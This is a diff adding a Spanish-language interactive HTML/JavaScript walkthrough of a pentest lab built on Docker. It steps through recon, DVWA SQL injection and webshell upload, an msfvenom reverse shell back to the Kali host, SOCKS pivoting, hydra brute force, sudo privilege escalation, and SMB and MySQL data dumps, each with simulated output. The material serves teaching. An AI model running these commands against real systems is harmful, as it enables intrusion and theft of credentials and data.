@@ -1,0 +1,633 @@
+<!DOCTYPE html>
+<html lang="es">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Esquema Interactivo - Laboratorio Pentest CFT</title>
+    <script src="https://cdn.tailwindcss.com"></script>
+    <script src="https://unpkg.com/lucide@latest"></script>
+    <style>
+        @import url('https://fonts.googleapis.com/css2?family=Fira+Code:wght@300;400;600;700&display=swap');
+
+        body {
+            font-family: 'Fira Code', monospace;
+            background-color: #050505;
+            color: #00ff00;
+            overflow-x: hidden;
+        }
+
+        .neon-text-green  { text-shadow: 0 0 5px #00ff00, 0 0 10px #00ff00; }
+        .neon-text-red    { text-shadow: 0 0 5px #ff0000, 0 0 10px #ff0000; }
+        .neon-text-cyan   { text-shadow: 0 0 5px #00ffff, 0 0 10px #00ffff; }
+        .neon-text-yellow { text-shadow: 0 0 5px #ffff00, 0 0 10px #ffff00; }
+
+        .neon-border-green  { box-shadow: 0 0 10px rgba(0,255,0,0.2), inset 0 0 10px rgba(0,255,0,0.1); border-color: #00ff00; }
+        .neon-border-red    { box-shadow: 0 0 15px rgba(255,0,0,0.4), inset 0 0 15px rgba(255,0,0,0.2); border-color: #ff0000; }
+        .neon-border-cyan   { box-shadow: 0 0 15px rgba(0,255,255,0.4), inset 0 0 15px rgba(0,255,255,0.2); border-color: #00ffff; }
+        .neon-border-yellow { box-shadow: 0 0 15px rgba(255,200,0,0.5), inset 0 0 15px rgba(255,200,0,0.2); border-color: #ffc800; }
+
+        ::-webkit-scrollbar { width: 8px; }
+        ::-webkit-scrollbar-track { background: #111; }
+        ::-webkit-scrollbar-thumb { background: #004400; border-radius: 4px; }
+        ::-webkit-scrollbar-thumb:hover { background: #00ff00; }
+
+        .path-line {
+            fill: none;
+            stroke-width: 2;
+            stroke-dasharray: 8 8;
+            opacity: 0;
+            transition: opacity 0.3s;
+        }
+        .path-active {
+            opacity: 1;
+            animation: dashMove 1s linear infinite;
+        }
+        @keyframes dashMove { to { stroke-dashoffset: -16; } }
+
+        .scanning  { stroke: #00ff00; }
+        .exploiting{ stroke: #ff0000; }
+        .pivoting  { stroke: #00ffff; stroke-dasharray: 4 4; }
+        .privesc   { stroke: #ffc800; stroke-dasharray: 6 3; }
+
+        .node {
+            transition: all 0.5s ease;
+            position: relative;
+            z-index: 10;
+        }
+        .node:hover { transform: scale(1.05); z-index: 20; }
+
+        .compromised-badge {
+            position: absolute;
+            top: -10px;
+            right: -10px;
+            font-size: 0.65rem;
+            padding: 2px 5px;
+            border-radius: 4px;
+            font-weight: bold;
+            opacity: 0;
+            transform: scale(0);
+            transition: all 0.3s cubic-bezier(0.175, 0.885, 0.32, 1.275);
+            color: white;
+        }
+        .node.compromised .compromised-badge {
+            opacity: 1;
+            transform: scale(1);
+            background: #ff0000;
+            box-shadow: 0 0 10px #ff0000;
+        }
+        .node.privesced .compromised-badge {
+            opacity: 1;
+            transform: scale(1);
+            background: #cc6600;
+            box-shadow: 0 0 10px #ffc800;
+        }
+
+        .radar-pulse {
+            position: absolute;
+            border-radius: 50%;
+            border: 2px solid #00ff00;
+            width: 100%;
+            height: 100%;
+            top: 0; left: 0;
+            opacity: 0;
+            pointer-events: none;
+        }
+        .is-scanning .radar-pulse {
+            animation: pulse-ring 1.5s cubic-bezier(0.215, 0.61, 0.355, 1) infinite;
+        }
+        @keyframes pulse-ring {
+            0%   { transform: scale(0.8); opacity: 0.5; }
+            100% { transform: scale(2);   opacity: 0; }
+        }
+
+        .grid-bg {
+            background-size: 40px 40px;
+            background-image:
+                linear-gradient(to right, rgba(0,255,0,0.05) 1px, transparent 1px),
+                linear-gradient(to bottom, rgba(0,255,0,0.05) 1px, transparent 1px);
+        }
+
+        /* Flag pill animation */
+        @keyframes flagPop {
+            0%   { transform: scale(0) rotate(-10deg); opacity: 0; }
+            60%  { transform: scale(1.2) rotate(3deg);  opacity: 1; }
+            100% { transform: scale(1)   rotate(0deg);  opacity: 1; }
+        }
+        .flag-pill {
+            animation: flagPop 0.4s ease forwards;
+        }
+
+        /* Progress bar */
+        #progress-bar {
+            transition: width 0.5s ease;
+        }
+    </style>
+</head>
+<body class="h-screen flex flex-col">
+
+    <!-- Header -->
+    <header class="bg-gray-900 border-b border-green-900 p-3 flex justify-between items-center z-20 shadow-md shadow-green-900/20 flex-shrink-0">
+        <div class="flex items-center gap-3">
+            <i data-lucide="terminal" class="text-green-400"></i>
+            <h1 class="text-lg font-bold neon-text-green tracking-wider">CFT_LAB_PENTEST<span class="text-gray-500">::</span>2026</h1>
+        </div>
+        <div class="flex items-center gap-5 text-xs text-gray-400">
+            <span class="flex items-center gap-1"><span class="w-2 h-2 rounded-full bg-green-500 shadow-[0_0_5px_#0f0]"></span> DMZ</span>
+            <span class="flex items-center gap-1"><span class="w-2 h-2 rounded-full bg-blue-500 shadow-[0_0_5px_#00f]"></span> RED INTERNA</span>
+            <!-- Flag Counter -->
+            <div class="flex items-center gap-2 border border-yellow-700 rounded px-2 py-1 bg-yellow-900/20">
+                <i data-lucide="flag" class="w-3 h-3 text-yellow-400"></i>
+                <span id="flag-counter" class="text-yellow-400 font-bold text-[11px]">FLAGS: 0 / 8</span>
+            </div>
+        </div>
+    </header>
+
+    <!-- Progress Bar -->
+    <div class="w-full h-1 bg-gray-900 flex-shrink-0">
+        <div id="progress-bar" class="h-full bg-green-600" style="width:0%"></div>
+    </div>
+
+    <!-- Main -->
+    <main class="flex-1 flex flex-col md:flex-row overflow-hidden relative">
+
+        <!-- Topology -->
+        <div id="topology-container" class="w-full md:w-2/3 h-1/2 md:h-full relative grid-bg p-4 flex flex-col justify-center flex-shrink-0">
+
+            <!-- Network backgrounds -->
+            <div class="absolute left-[18%] top-[10%] bottom-[10%] w-[36%] border border-green-900/50 bg-green-900/10 rounded-lg pointer-events-none z-0">
+                <span class="absolute -top-3 left-4 bg-[#050505] px-2 text-[10px] text-green-600 font-bold">RED DMZ (10.50.10.0/24)</span>
+            </div>
+            <div class="absolute right-[4%] top-[5%] bottom-[5%] w-[36%] border border-blue-900/50 bg-blue-900/10 rounded-lg pointer-events-none z-0">
+                <span class="absolute -top-3 left-4 bg-[#050505] px-2 text-[10px] text-blue-500 font-bold">RED CORPORATIVA (10.50.20.0/24)</span>
+            </div>
+
+            <svg id="lines-svg" class="absolute inset-0 w-full h-full pointer-events-none z-10"></svg>
+
+            <div class="flex h-full w-full items-center justify-between px-6 relative z-20">
+
+                <!-- Kali -->
+                <div id="node-kali" class="node flex flex-col items-center w-24">
+                    <div class="w-14 h-14 rounded-lg bg-gray-900 border-2 neon-border-green flex items-center justify-center relative">
+                        <i data-lucide="skull" class="text-green-400 w-7 h-7"></i>
+                        <div class="radar-pulse"></div>
+                    </div>
+                    <div class="mt-2 text-center">
+                        <p class="font-bold text-xs text-white">Kali Auditor</p>
+                        <p class="text-[9px] text-green-500">10.50.10.99</p>
+                    </div>
+                </div>
+
+                <!-- Web / Pivot -->
+                <div id="node-web" class="node flex flex-col items-center w-28 relative left-[-1rem]">
+                    <div class="compromised-badge">ROOTED</div>
+                    <div class="w-14 h-14 rounded-lg bg-gray-900 border-2 border-gray-700 flex items-center justify-center relative">
+                        <i data-lucide="globe" class="text-gray-300 w-7 h-7"></i>
+                        <div class="radar-pulse"></div>
+                    </div>
+                    <div class="mt-2 text-center bg-gray-900/80 p-1 rounded text-[10px]">
+                        <p class="font-bold text-xs text-white">DVWA Web</p>
+                        <p class="text-green-500">10.50.10.10</p>
+                        <p class="text-blue-400 border-t border-gray-700 mt-1 pt-1">10.50.20.10</p>
+                        <p class="text-[9px] text-yellow-500 mt-0.5">Dual-Homed · Pivot</p>
+                    </div>
+                </div>
+
+                <!-- Red Interna (2x2 grid) -->
+                <div class="flex flex-col gap-6 w-44 relative right-2">
+                    <div class="flex justify-between">
+                        <!-- FTP -->
+                        <div id="node-ftp" class="node flex flex-col items-center w-18">
+                            <div class="compromised-badge">ROOTED</div>
+                            <div class="w-11 h-11 rounded-lg bg-gray-900 border-2 border-gray-700 flex items-center justify-center">
+                                <i data-lucide="folder-sync" class="text-gray-300 w-5 h-5"></i>
+                            </div>
+                            <div class="mt-1 text-center">
+                                <p class="font-bold text-[10px] text-white">FTP Legacy</p>
+                                <p class="text-[9px] text-blue-400">10.50.20.30</p>
+                            </div>
+                        </div>
+                        <!-- SSH -->
+                        <div id="node-ssh" class="node flex flex-col items-center w-18">
+                            <div class="compromised-badge">ROOTED</div>
+                            <div class="w-11 h-11 rounded-lg bg-gray-900 border-2 border-gray-700 flex items-center justify-center">
+                                <i data-lucide="key" class="text-gray-300 w-5 h-5"></i>
+                            </div>
+                            <div class="mt-1 text-center">
+                                <p class="font-bold text-[10px] text-white">SSH Admin</p>
+                                <p class="text-[9px] text-blue-400">10.50.20.40</p>
+                            </div>
+                        </div>
+                    </div>
+                    <div class="flex justify-between">
+                        <!-- SMB -->
+                        <div id="node-smb" class="node flex flex-col items-center w-18">
+                            <div class="compromised-badge">ROOTED</div>
+                            <div class="w-11 h-11 rounded-lg bg-gray-900 border-2 border-gray-700 flex items-center justify-center">
+                                <i data-lucide="hard-drive" class="text-gray-300 w-5 h-5"></i>
+                            </div>
+                            <div class="mt-1 text-center">
+                                <p class="font-bold text-[10px] text-white">SMB Files</p>
+                                <p class="text-[9px] text-blue-400">10.50.20.50</p>
+                            </div>
+                        </div>
+                        <!-- DB -->
+                        <div id="node-db" class="node flex flex-col items-center w-18">
+                            <div class="compromised-badge">ROOTED</div>
+                            <div class="w-11 h-11 rounded-lg bg-gray-900 border-2 border-gray-700 flex items-center justify-center">
+                                <i data-lucide="database" class="text-gray-300 w-5 h-5"></i>
+                            </div>
+                            <div class="mt-1 text-center">
+                                <p class="font-bold text-[10px] text-white">MySQL DB</p>
+                                <p class="text-[9px] text-blue-400">10.50.20.20</p>
+                            </div>
+                        </div>
+                    </div>
+                </div>
+
+            </div>
+        </div>
+
+        <!-- Right Panel -->
+        <div class="w-full md:w-1/3 h-1/2 md:h-full bg-gray-950 border-t md:border-t-0 md:border-l border-green-900 flex flex-col">
+
+            <!-- Step info -->
+            <div class="p-4 border-b border-green-900/50 bg-gray-900/50 flex-shrink-0">
+                <!-- Step indicator -->
+                <div class="flex items-center justify-between mb-2">
+                    <span id="step-badge" class="text-[10px] text-gray-500 uppercase tracking-widest"></span>
+                    <span id="step-num" class="text-[10px] text-gray-600"></span>
+                </div>
+                <h2 class="text-base font-bold text-white mb-1" id="step-title">Fase 0: Preparación</h2>
+                <p class="text-xs text-gray-400 leading-relaxed" id="step-desc">Inicializando entorno Docker Compose.</p>
+
+                <!-- Flags earned this step -->
+                <div id="flags-earned" class="mt-2 flex flex-wrap gap-1 min-h-[20px]"></div>
+
+                <div class="flex gap-2 mt-3">
+                    <button onclick="prevStep()" id="btn-prev" disabled
+                        class="px-3 py-1.5 bg-gray-800 hover:bg-gray-700 border border-green-700 rounded text-xs transition-colors text-white disabled:opacity-30">
+                        <i data-lucide="chevron-left" class="w-3 h-3 inline"></i> Anterior
+                    </button>
+                    <button onclick="nextStep()" id="btn-next"
+                        class="flex-1 px-3 py-1.5 bg-green-900/30 hover:bg-green-800/50 border border-green-500 rounded text-xs font-bold transition-colors text-green-400 neon-text-green">
+                        Siguiente Paso <i data-lucide="chevron-right" class="w-3 h-3 inline"></i>
+                    </button>
+                </div>
+            </div>
+
+            <!-- Terminal -->
+            <div class="flex-1 p-3 flex flex-col bg-[#0a0a0a] overflow-hidden">
+                <div class="flex gap-1.5 mb-2 flex-shrink-0">
+                    <div class="w-3 h-3 rounded-full bg-red-500"></div>
+                    <div class="w-3 h-3 rounded-full bg-yellow-500"></div>
+                    <div class="w-3 h-3 rounded-full bg-green-500"></div>
+                    <span class="text-[10px] text-gray-500 ml-2">root@kali:~/pentest</span>
+                </div>
+                <div id="terminal-output" class="flex-1 overflow-y-auto text-[11px] text-green-400 whitespace-pre-wrap pb-2 leading-relaxed">
+                    <span class="text-gray-500"># Entorno preparado. Presiona "Siguiente Paso" para iniciar el pentest.</span>
+                </div>
+            </div>
+
+        </div>
+    </main>
+
+    <script>
+        lucide.createIcons();
+
+        let currentStep = 0;
+        let typingTimeout = null;
+
+        // ================================================================
+        // FASES DEL ATAQUE
+        // flags = número acumulado de flags obtenidas hasta este paso
+        // newFlags = flags ganadas en ESTE paso (para mostrar como píldoras)
+        // ================================================================
+        const steps = [
+            {
+                title: "Fase 0: Preparación",
+                badge: "setup",
+                desc: "Entorno Docker inicializado. 6 contenedores corriendo: Kali en la DMZ, servidor web dual-homed (pivot), y 4 servicios en la red corporativa interna.",
+                cmd: "docker compose ps",
+                output: "NAME                  IMAGE                  STATUS\nempresa-web-publica   vulnerables/web-dvwa   running\nempresa-db-interna    mysql:5.7              running\nempresa-ftp-legado    fauria/vsftpd          running\nempresa-ssh-admin     custom-ubuntu          running\nempresa-smb-archivos  custom-ubuntu+samba    running\nkali-auditor          kali-rolling           running\n\n$ ip addr show eth0 | grep inet\n    inet 10.50.10.99/24 brd 10.50.10.255",
+                flags: 0, newFlags: [],
+                actions: []
+            },
+            {
+                title: "Fase 1: Reconocimiento DMZ",
+                badge: "recon",
+                desc: "nmap revela Apache con DVWA en 10.50.10.10. Gobuster con extensión .txt descubre flag_enum.txt expuesto sin autenticación — primer hallazgo.",
+                cmd: "nmap -sV -sC -T4 10.50.10.10\ngobuster dir -u http://10.50.10.10 -w /usr/share/wordlists/dirb/common.txt -x php,txt -t 30",
+                output: "PORT   STATE SERVICE  VERSION\n80/tcp open  http     Apache httpd 2.4.38 ((Debian))\n|_http-title: Damn Vulnerable Web Application (DVWA)\n|_http-server-header: Apache/2.4.38 (Debian)\n\n[gobuster]\n/index.php            (Status: 302)\n/config               (Status: 301)\n/hackable             (Status: 301)\n/flag_enum.txt        (Status: 200) [Size: 396]\n\n$ curl http://10.50.10.10/flag_enum.txt\nFLAG{F1_ENUM_G0BUST3R_CFT2026}",
+                flags: 1, newFlags: ["F1: ENUM"],
+                actions: [
+                    { type: 'scan', from: 'kali', to: 'web', style: 'scanning' }
+                ]
+            },
+            {
+                title: "Fase 2: Explotación Web (DVWA)",
+                badge: "exploit",
+                desc: "SQLMap vuelca hashes MD5 de usuarios. File Upload sin validación permite subir webshell PHP. Con RCE se accede a /flag_rce.txt, fuera del webroot.",
+                cmd: "sqlmap -u 'http://10.50.10.10/vulnerabilities/sqli/?id=1&Submit=Submit' \\\n  --cookie='PHPSESSID=abc123; security=low' -D dvwa -T users --dump --batch\n\nmsfvenom -p php/meterpreter/reverse_tcp LHOST=10.50.10.99 LPORT=4444 -f raw -o shell.php\n# Subir shell.php vía DVWA File Upload\n\ncurl 'http://10.50.10.10/hackable/uploads/cmd.php?cmd=cat+/flag_rce.txt'",
+                output: "[sqlmap] Dumping table users...\nuser    | password\n--------+----------------------------------\nadmin   | 5f4dcc3b5aa765d61d8327deb882cf99  (password)\ngordonb | e99a18c428cb38d5f260853678922e03  (abc123)\n\n[msfvenom] Payload size: 1111 bytes. Saved as: shell.php\n[DVWA] File successfully uploaded to: hackable/uploads/shell.php\n\nFLAG{F2_RCE_W3BSHELL_CFT2026}",
+                flags: 2, newFlags: ["F2: RCE"],
+                actions: [
+                    { type: 'exploit', from: 'kali', to: 'web', style: 'exploiting' },
+                    { type: 'compromise', target: 'web', class: 'neon-border-red' }
+                ]
+            },
+            {
+                title: "Fase 3: Post-Explotación (Reverse Shell)",
+                badge: "post-exploit",
+                desc: "Metasploit recibe la conexión inversa desde DVWA. ipconfig confirma que el servidor es dual-homed: 10.50.10.10 (DMZ) y 10.50.20.10 (Red Interna). Punto de pivote confirmado.",
+                cmd: "msfconsole -q\nuse exploit/multi/handler\nset payload php/meterpreter/reverse_tcp\nset LHOST 10.50.10.99 ; set LPORT 4444\nrun",
+                output: "[*] Started reverse TCP handler on 10.50.10.99:4444\n[*] Sending stage (39282 bytes) to 10.50.10.10\n[*] Meterpreter session 1 opened\n\nmeterpreter > sysinfo\nComputer : empresa-web-publica\nOS       : Linux 5.10.0 (Debian)\n\nmeterpreter > ipconfig\neth0: 10.50.10.10/24  (DMZ)\neth1: 10.50.20.10/24  (RED CORPORATIVA)\n\n[+] Servidor dual-homed confirmado — punto de pivote activo",
+                flags: 2, newFlags: [],
+                actions: [
+                    { type: 'scan', from: 'web', to: 'kali', style: 'exploiting' }
+                ]
+            },
+            {
+                title: "Fase 3b: Configurando Pivoting (SOCKS5)",
+                badge: "pivot",
+                desc: "Se configura autoroute hacia la red interna y un proxy SOCKS5. El servidor DVWA actúa como router oculto. Proxychains redirige todo el tráfico de Kali a través del pivot.",
+                cmd: "meterpreter > run post/multi/manage/autoroute SUBNET=10.50.20.0\nmeterpreter > background\n\nuse auxiliary/server/socks_proxy\nset SRVPORT 1080 ; set VERSION 5 ; set SRVHOST 127.0.0.1\nrun -j",
+                output: "[*] Adding route to 10.50.20.0/255.255.255.0 via session 1\n[+] Route added successfully\n\n[*] Auxiliary module running as background job 0.\n[*] Starting SOCKS5 proxy on 127.0.0.1:1080\n\n# Verificar pivoting:\nproxychains ping -c 2 10.50.20.20\n[proxychains] chain: 127.0.0.1:1080 -> 10.50.20.20\n64 bytes from 10.50.20.20: icmp_seq=1 ttl=64\n[+] Red interna ahora accesible desde Kali",
+                flags: 2, newFlags: [],
+                actions: [
+                    { type: 'pivot', target: 'web', class: 'neon-border-cyan text-cyan-400' }
+                ]
+            },
+            {
+                title: "Fase 4: Reconocimiento Red Interna",
+                badge: "recon",
+                desc: "Usando proxychains, nmap descubre 4 servicios en la red corporativa — hasta ahora inaccesibles desde Kali sin el pivote.",
+                cmd: "proxychains nmap -sT -sV -Pn -T3 10.50.20.0/24",
+                output: "[proxychains] chain: 127.0.0.1:1080 -> 10.50.20.x\n\nHost: 10.50.20.20  Ports: 3306/open/tcp MySQL 5.7.44\nHost: 10.50.20.30  Ports: 21/open/tcp  vsftpd 3.0.3\nHost: 10.50.20.40  Ports: 22/open/tcp  OpenSSH 8.9p1 Ubuntu\nHost: 10.50.20.50  Ports: 445/open/tcp Samba smbd 4.x\n\n[+] 4 hosts descubiertos en red corporativa",
+                flags: 2, newFlags: [],
+                actions: [
+                    { type: 'scan', from: 'kali', to: 'web', style: 'pivoting' },
+                    { type: 'scan', from: 'web', to: 'ftp', style: 'scanning' },
+                    { type: 'scan', from: 'web', to: 'ssh', style: 'scanning' },
+                    { type: 'scan', from: 'web', to: 'smb', style: 'scanning' },
+                    { type: 'scan', from: 'web', to: 'db',  style: 'scanning' }
+                ]
+            },
+            {
+                title: "Fase 5.1: FTP — Credenciales por Defecto",
+                badge: "exploit",
+                desc: "Hydra encuentra credenciales por defecto en vsftpd (msfadmin/msfadmin). El protocolo FTP transmite todo en texto plano. Se descarga FLAG.txt del servidor.",
+                cmd: "proxychains hydra -l msfadmin -P /usr/share/wordlists/rockyou.txt ftp://10.50.20.30 -t 4\n\nproxychains ftp 10.50.20.30\n# msfadmin / msfadmin\nftp> ls\nftp> get FLAG.txt",
+                output: "[21][ftp] host: 10.50.20.30  login: msfadmin  password: msfadmin\n\nConnected to 10.50.20.30.\n220 (vsFTPd 3.0.3)\nName: msfadmin\n331 Please specify the password.\n230 Login successful.\n\nftp> ls -la\n  FLAG.txt\n  reportes/\n\nftp> get FLAG.txt\nFLAG{F3_FTP_P1V0T_CR3D_CFT2026}",
+                flags: 3, newFlags: ["F3: FTP"],
+                actions: [
+                    { type: 'scan',      from: 'kali', to: 'web', style: 'pivoting' },
+                    { type: 'exploit',   from: 'web',  to: 'ftp', style: 'exploiting' },
+                    { type: 'compromise', target: 'ftp', class: 'neon-border-red' }
+                ]
+            },
+            {
+                title: "Fase 5.2: SSH — Fuerza Bruta + Acceso",
+                badge: "exploit",
+                desc: "Hydra revela contraseñas débiles en admin y root. El .bash_history del administrador filtra credenciales de otros servicios internos — hallazgo crítico de OPSEC.",
+                cmd: "proxychains hydra -L usuarios_ssh.txt -P passwords_lab.txt ssh://10.50.20.40 -t 4\n\nproxychains ssh admin@10.50.20.40   # admin123\ncat /home/admin/.bash_history\ncat /home/admin/flag.txt",
+                output: "[22][ssh] host: 10.50.20.40  login: admin     password: admin123\n[22][ssh] host: 10.50.20.40  login: root      password: toor\n[22][ssh] host: 10.50.20.40  login: empleado  password: empleado2024\n\n$ cat /home/admin/.bash_history\nmysql -h 10.50.20.20 -u root -proot_compromised_pass cft_valparaiso\nsmbclient //10.50.20.50/confidencial -U empleado%empleado123\nftp 10.50.20.30\n\n$ cat /home/admin/flag.txt\nFLAG{F4_SSH_ADM1N_BRUT3_CFT2026}",
+                flags: 4, newFlags: ["F4: SSH admin"],
+                actions: [
+                    { type: 'scan',      from: 'kali', to: 'web', style: 'pivoting' },
+                    { type: 'exploit',   from: 'web',  to: 'ssh', style: 'exploiting' },
+                    { type: 'compromise', target: 'ssh', class: 'neon-border-red' }
+                ]
+            },
+            {
+                title: "Fase 5.3: SSH — Escalación de Privilegios",
+                badge: "privesc",
+                desc: "Como 'empleado', sudo -l revela NOPASSWD en /usr/bin/find (misconfiguration). find -exec escala a root sin contraseña. También se detecta SUID en python3 (GTFOBins).",
+                cmd: "proxychains ssh empleado@10.50.20.40   # empleado2024\n\n# Reconocimiento de vectores\nsudo -l\nfind / -perm -4000 -type f 2>/dev/null\n\n# Vector 1: sudo misconfiguration\nsudo find . -exec /bin/sh \\; -quit\n\n# Verificar escalación\nid\ncat /root/flag.txt",
+                output: "$ sudo -l\n(root) NOPASSWD: /usr/bin/find\n\n$ find / -perm -4000 -type f 2>/dev/null\n/usr/bin/python3.10   <-- SUID (vector alternativo)\n/usr/bin/passwd\n/usr/bin/sudo\n\n$ sudo find . -exec /bin/sh \\; -quit\n\n# id\nuid=0(root) gid=0(root) groups=0(root)\n\n# cat /root/flag.txt\nFLAG{F4_SSH_R00T_PR1V_CFT2026}\n\n# cat /home/admin/scripts/conectar_db.sh\nmysql -h 10.50.20.20 -u root -proot_compromised_pass cft_valparaiso",
+                flags: 5, newFlags: ["F5: SSH root (privesc)"],
+                actions: [
+                    { type: 'scan',    from: 'kali', to: 'web', style: 'pivoting' },
+                    { type: 'privesc', from: 'web',  to: 'ssh', style: 'privesc' }
+                ]
+            },
+            {
+                title: "Fase 5.4: SMB — Enumeración y Exfiltración",
+                badge: "exploit",
+                desc: "Share 'compartido' es accesible sin autenticación y expone el organigrama con IPs internas. Hydra crackea el share 'confidencial' (empleado/empleado123) y revela credenciales de toda la infraestructura.",
+                cmd: "# Share público (anónimo)\nproxychains smbclient //10.50.20.50/compartido -N\n> ls  ;  get organigrama_2025.txt  ;  get FLAG.txt\n\n# Fuerza bruta share confidencial\nproxychains hydra -l empleado -P passwords_lab.txt smb://10.50.20.50 -t 1\n\n# Share confidencial con credenciales\nproxychains smbclient //10.50.20.50/confidencial -U empleado%empleado123\n> get accesos_sistemas.txt  ;  get FLAG.txt",
+                output: "# SHARE COMPARTIDO (anónimo)\nAnonymous login successful\n  organigrama_2025.txt   -- emails, roles, IPs internas\n  contactos_ti.txt       -- IPs: DB=10.50.20.20, FTP=10.50.20.30\n  FLAG.txt\nFLAG{F5_SMB_PUB_AN0N1M0_CFT2026}\n\n# HYDRA SMB\n[445][smb] login: empleado  password: empleado123\n\n# SHARE CONFIDENCIAL\n  nomina_2025.txt        -- salarios y RUTs de empleados\n  accesos_sistemas.txt   -- DB: root/root_compromised_pass\n  contratos_2025.txt     -- contratos con proveedores\n  FLAG.txt\nFLAG{F5_SMB_C0NF1D_CR3D_CFT2026}",
+                flags: 7, newFlags: ["F6: SMB público", "F7: SMB confidencial"],
+                actions: [
+                    { type: 'scan',      from: 'kali', to: 'web', style: 'pivoting' },
+                    { type: 'exploit',   from: 'web',  to: 'smb', style: 'exploiting' },
+                    { type: 'compromise', target: 'smb', class: 'neon-border-red' }
+                ]
+            },
+            {
+                title: "Fase 5.5: MySQL — Exfiltración de Base de Datos",
+                badge: "exfil",
+                desc: "Con credenciales exfiltradas del share SMB, se accede a la DB corporativa. Se vuelcan 10 empleados, hashes MD5 crackeables con John, nóminas, logs de acceso y el flag final.",
+                cmd: "proxychains mariadb -h 10.50.20.20 -u root -proot_compromised_pass\n\nUSE cft_valparaiso;\nSHOW TABLES;\nSELECT usuario, password_hash, rol FROM usuarios_sistema;\nSELECT * FROM _flag_ctf;",
+                output: "Welcome to the MariaDB monitor.\n\nSHOW TABLES:\n  empleados\n  logs_acceso\n  nominas\n  usuarios_sistema\n  _flag_ctf\n\nSELECT usuario, password_hash, rol FROM usuarios_sistema:\n  admin      | 5f4dcc3b... (password)  | admin\n  sfuentes   | 21232f29... (admin)     | admin\n  fherrera   | d8578edf... (qwerty)    | usuario\n  mcontreras | 0d107d09... (letmein)   | usuario\n  backup_usr | e10adc39... (123456)    | auditor\n\nSELECT * FROM _flag_ctf:\nFLAG{F5_MYSQL_D4T4_3XF1L7R4T10N_CFT2026}\n\n[*] OBJETIVO COMPLETADO — RED INTERNA TOTALMENTE COMPROMETIDA",
+                flags: 8, newFlags: ["F8: MySQL DB"],
+                actions: [
+                    { type: 'scan',      from: 'kali', to: 'web', style: 'pivoting' },
+                    { type: 'exploit',   from: 'web',  to: 'db',  style: 'exploiting' },
+                    { type: 'compromise', target: 'db', class: 'neon-border-red' }
+                ]
+            }
+        ];
+
+        // ================================================================
+        // RENDER
+        // ================================================================
+        function renderStep() {
+            const step = steps[currentStep];
+
+            // Textos
+            document.getElementById('step-title').innerText = step.title;
+            document.getElementById('step-desc').innerText  = step.desc;
+            document.getElementById('step-badge').innerText = step.badge.toUpperCase();
+            document.getElementById('step-num').innerText   = `${currentStep + 1} / ${steps.length}`;
+
+            // Botones
+            const btnPrev = document.getElementById('btn-prev');
+            const btnNext = document.getElementById('btn-next');
+            btnPrev.disabled = currentStep === 0;
+
+            if (currentStep === steps.length - 1) {
+                btnNext.innerHTML = '<i data-lucide="check" class="w-3 h-3 inline"></i> Completado';
+                btnNext.disabled  = true;
+                btnNext.className = btnNext.className
+                    .replace('border-green-500', 'border-gray-500')
+                    .replace('text-green-400', 'text-gray-400');
+            } else {
+                btnNext.innerHTML = 'Siguiente Paso <i data-lucide="chevron-right" class="w-3 h-3 inline"></i>';
+                btnNext.disabled  = false;
+            }
+            lucide.createIcons();
+
+            // Progress bar
+            const pct = (currentStep / (steps.length - 1)) * 100;
+            document.getElementById('progress-bar').style.width = pct + '%';
+
+            // Flag counter
+            const total = step.flags;
+            document.getElementById('flag-counter').textContent = `FLAGS: ${total} / 8`;
+            if (total === 8) {
+                document.getElementById('flag-counter').classList.add('neon-text-yellow');
+            }
+
+            // Flag pills para este paso
+            const pillContainer = document.getElementById('flags-earned');
+            pillContainer.innerHTML = '';
+            if (step.newFlags && step.newFlags.length > 0) {
+                step.newFlags.forEach(f => {
+                    const pill = document.createElement('span');
+                    pill.className = 'flag-pill text-[9px] bg-yellow-900/60 border border-yellow-600 text-yellow-300 rounded px-1.5 py-0.5';
+                    pill.textContent = '🚩 ' + f;
+                    pillContainer.appendChild(pill);
+                });
+            }
+
+            // Limpiar nodos y SVG
+            document.querySelectorAll('.node').forEach(n => n.classList.remove('is-scanning'));
+            document.getElementById('lines-svg').innerHTML = '';
+            resetNodes();
+            for (let i = 0; i <= currentStep; i++) {
+                applyActions(steps[i].actions, i === currentStep);
+            }
+
+            // Terminal
+            typeText(`┌──(root㉿kali)-[~/pentest]\n└─$ ${step.cmd}\n\n${step.output}`);
+        }
+
+        function resetNodes() {
+            ['kali','web','ftp','ssh','smb','db'].forEach(id => {
+                const el = document.getElementById('node-' + id);
+                if (!el) return;
+                const inner = el.querySelector('div');
+                // Strip all neon border classes
+                inner.className = inner.className
+                    .replace(/neon-border-red|neon-border-cyan|neon-border-yellow|border-gray-700/g, 'border-gray-700');
+                el.classList.remove('compromised', 'privesced');
+                if (id === 'kali') {
+                    inner.className = inner.className.replace('border-gray-700', 'neon-border-green');
+                }
+            });
+        }
+
+        function applyActions(actions, isCurrent) {
+            actions.forEach(act => {
+                if (act.type === 'scan' || act.type === 'exploit') {
+                    if (isCurrent) {
+                        drawLine(act.from, act.to, act.style);
+                        document.getElementById('node-' + act.from).classList.add('is-scanning');
+                    }
+                } else if (act.type === 'privesc') {
+                    if (isCurrent) {
+                        drawLine(act.from, act.to, act.style);
+                        document.getElementById('node-' + act.from).classList.add('is-scanning');
+                    }
+                    // SSH node gets a yellow glow during privesc, stays red if already compromised
+                    const el = document.getElementById('node-' + act.to);
+                    if (!el.classList.contains('compromised')) {
+                        el.classList.add('privesced');
+                        el.querySelector('div').className =
+                            el.querySelector('div').className.replace('border-gray-700','neon-border-yellow');
+                    }
+                } else if (act.type === 'compromise') {
+                    const el = document.getElementById('node-' + act.target);
+                    el.classList.add('compromised');
+                    el.classList.remove('privesced');
+                    const inner = el.querySelector('div');
+                    inner.className = inner.className
+                        .replace('border-gray-700','neon-border-red')
+                        .replace('neon-border-cyan','neon-border-red')
+                        .replace('neon-border-yellow','neon-border-red');
+                } else if (act.type === 'pivot') {
+                    const el = document.getElementById('node-' + act.target);
+                    if (!el.classList.contains('compromised')) {
+                        el.querySelector('div').className =
+                            el.querySelector('div').className.replace('border-gray-700', act.class);
+                    }
+                }
+            });
+        }
+
+        // ================================================================
+        // SVG LINES
+        // ================================================================
+        function drawLine(fromId, toId, styleClass) {
+            const fromEl = document.getElementById('node-' + fromId);
+            const toEl   = document.getElementById('node-' + toId);
+            const cont   = document.getElementById('topology-container');
+            const svg    = document.getElementById('lines-svg');
+            if (!fromEl || !toEl || !cont || !svg) return;
+
+            const cR = cont.getBoundingClientRect();
+            const fR = fromEl.getBoundingClientRect();
+            const tR = toEl.getBoundingClientRect();
+
